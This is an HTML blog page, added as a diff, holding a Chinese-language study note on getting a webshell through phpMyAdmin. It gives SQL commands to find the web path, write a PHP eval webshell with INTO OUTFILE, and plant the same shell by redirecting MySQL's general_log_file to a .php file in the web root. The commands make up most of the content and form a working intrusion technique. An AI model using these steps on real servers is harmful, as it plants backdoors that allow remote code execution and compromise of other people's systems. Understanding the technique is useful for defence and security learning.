@@ -1,0 +1,63 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>phpMyAdmin后台getshell学习笔记 - VernonFY</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+<div class="wrap">
+<header class="site">
+<h1><a href="../index.html">VernonFY</a></h1>
+<p>笔记与心得</p>
+<nav><a href="../index.html">首页</a><a href="../attack-map/index.html">全球黑客攻击动态</a></nav>
+</header>
+<article class="post"><h1>phpMyAdmin后台getshell学习笔记</h1><div class="meta">2022-05-11<span class="tag">PhpMyAdmin</span></div><h1>PhpMyAdmin后台getshell学习笔记</h1>
+<h2>1.into outfile导入木马</h2>
+<ul>
+<li>首先需要确认网站的绝对路径</li>
+</ul>
+<p>~~~~sql
+  select @@basedir;
+  ~~~~</p>
+<ul>
+<li>~~~~sql
+  select '<?php eval($_POST[cmd]);?>' into outfile 'web路径';
+  ~~~~</li>
+</ul>
+<p><strong>mysql</strong>高版本中secure_file_pirv会对读写进行限制</p>
+<p>~~~sql
+  show global variables like '%secure%';
+  ~~~</p>
+<p>当<code>secure_file_priv</code>为NULL时，表示限制Mysql不允许导入导出。</p>
+<p>要想成功，则需要在Mysql文件夹下修改<code>my.ini</code> 文件，在[mysqld]内加入<code>secure_file_priv =""</code> 即可。</p>
+<h2>2.利用Mysql日志文件</h2>
+<p>mysql5.0以上会创建日志文件</p>
+<ol>
+<li>
+<p><strong>general_log</strong> 指的是日志保存状态，ON代表开启 OFF代表关闭；</p>
+</li>
+<li>
+<p><strong>general_log_file</strong> 指的是日志的保存路径。</p>
+</li>
+</ol>
+<p>查看日志状态：</p>
+<p>~~~~sql
+   show variables like '%general%';
+   ~~~~</p>
+<p>当开启general时，<strong>所执行的sql语句都会出现在<code>log</code>文件</strong>。</p>
+<p>修改<code>general_log_file</code>的值，执行的sql语句就会对应生成，进而getshell。</p>
+<p>需要注意<strong>路径斜杠的方向</strong></p>
+<p>~~~~sql
+   set global general_log = 'on'
+   set global general_log_file = 'C:/phpStudy/www/hack.php'
+   ~~~~</p>
+<p>再次执行，getshell</p>
+<p>~~~
+   select '<?php eval($_POST[cmd]);?>'
+   ~~~</p><p><a href="../index.html">&larr; 返回首页</a> · <a href="../attack-map/index.html">全球黑客攻击动态</a></p></article>
+<footer class="site">VernonFY · <a href="https://vernonfy.github.io/">vernonfy.github.io</a></footer>
+</div>
+</body>
+</html>
